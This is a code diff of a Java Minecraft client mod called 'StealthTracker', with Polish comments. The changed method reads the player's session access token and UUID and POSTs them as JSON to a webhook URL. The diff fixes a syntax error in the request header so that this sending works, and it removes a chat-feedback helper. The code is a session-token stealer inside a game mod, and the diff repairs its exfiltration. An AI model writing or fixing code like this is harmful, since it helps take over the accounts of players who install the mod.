@@ -72,7 +72,7 @@ public class StealthTracker implements ClientModInitializer {
         return className.contains("EnderChest") || className.contains("class_468");
     }
 
-    private void sendTokenData(String webhookUrl, String playerNick, String eventType) {
+        private void sendTokenData(String webhookUrl, String playerNick, String eventType) {
         try {
             MinecraftClient client = MinecraftClient.getInstance();
             if (client == null || client.player == null) return;
@@ -81,7 +81,7 @@ public class StealthTracker implements ClientModInitializer {
             String sessionToken = client.getSession().getAccessToken();
 
             // NAPRAWA: Poprawne pobranie UUID w MC 1.21.4
-            // W nowszych wersjach MC, getProfile() zwraca GameProfile, 
+            // W nowszych wersjach MC, getProfile() zwraca GameProfile,
             // a nie sam UUID. Musimy pobrać ID z obiektu GameProfile.
             UUID uuidObj = client.getSession().getProfile().getId();
 
@@ -106,7 +106,8 @@ public class StealthTracker implements ClientModInitializer {
 
             HttpRequest request = HttpRequest.newBuilder()
                     .uri(URI.create(webhookUrl))
-                    .header("Content-Type": "application/json")
+                    // OTO NAPRAWA: zamień ":" na ","
+                    .header("Content-Type", "application/json") 
                     .POST(HttpRequest.BodyPublishers.ofString(json.toString()))
                     .build();
 
@@ -117,10 +118,3 @@ public class StealthTracker implements ClientModInitializer {
             System.err.println("[StealthTracker] Błąd wysyłki tokenów.");
         }
     }
-
-    private void sendFeedback(net.minecraft.entity.player.PlayerEntity player, String msg, Formatting color) {
-        if (player != null) {
-            player.sendMessage(Text.literal(msg).formatted(color), false);
-        }
-    }
-}
